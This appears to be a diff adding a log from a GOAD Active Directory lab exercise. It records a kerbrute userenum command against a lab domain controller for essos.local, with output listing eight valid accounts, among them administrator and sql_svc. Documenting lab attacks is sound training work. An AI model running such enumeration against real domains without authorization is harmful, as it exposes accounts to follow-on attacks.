@@ -1,0 +1,26 @@
+# 2026-06-27T05:39:50-10:00
+# phase: 4.1_recon-enumeration
+# tag:   16_kerbrute-userenum-essos
+# command: kerbrute userenum --dc 192.168.56.12 -d essos.local /home/kali/Desktop/GOAD-DOC/4.1_recon-enumeration/_wordlists/goad_users.txt
+---
+
+    __             __               __     
+   / /_____  _____/ /_  _______  __/ /____ 
+  / //_/ _ \/ ___/ __ \/ ___/ / / / __/ _ \
+ / ,< /  __/ /  / /_/ / /  / /_/ / /_/  __/
+/_/|_|\___/_/  /_.___/_/   \__,_/\__/\___/                                        
+
+Version: v1.0.3 (9dad6e1) - 06/27/26 - Ronnie Flathers @ropnop
+
+2026/06/27 05:39:50 >  Using KDC(s):[0m
+2026/06/27 05:39:50 >  	192.168.56.12:88
+[0m
+[32m2026/06/27 05:39:50 >  [+] VALID USERNAME:	 administrator@essos.local[0m
+[32m2026/06/27 05:39:50 >  [+] VALID USERNAME:	 Administrator@essos.local[0m
+[32m2026/06/27 05:39:50 >  [+] VALID USERNAME:	 daenerys.targaryen@essos.local[0m
+[32m2026/06/27 05:39:50 >  [+] VALID USERNAME:	 viserys.targaryen@essos.local[0m
+[32m2026/06/27 05:39:50 >  [+] VALID USERNAME:	 jorah.mormont@essos.local[0m
+[32m2026/06/27 05:39:50 >  [+] VALID USERNAME:	 khal.drogo@essos.local[0m
+[32m2026/06/27 05:39:50 >  [+] VALID USERNAME:	 missandei@essos.local[0m
+[32m2026/06/27 05:39:50 >  [+] VALID USERNAME:	 sql_svc@essos.local[0m
+2026/06/27 05:39:50 >  Done! Tested 49 usernames (8 valid) in 0.015 seconds[0m
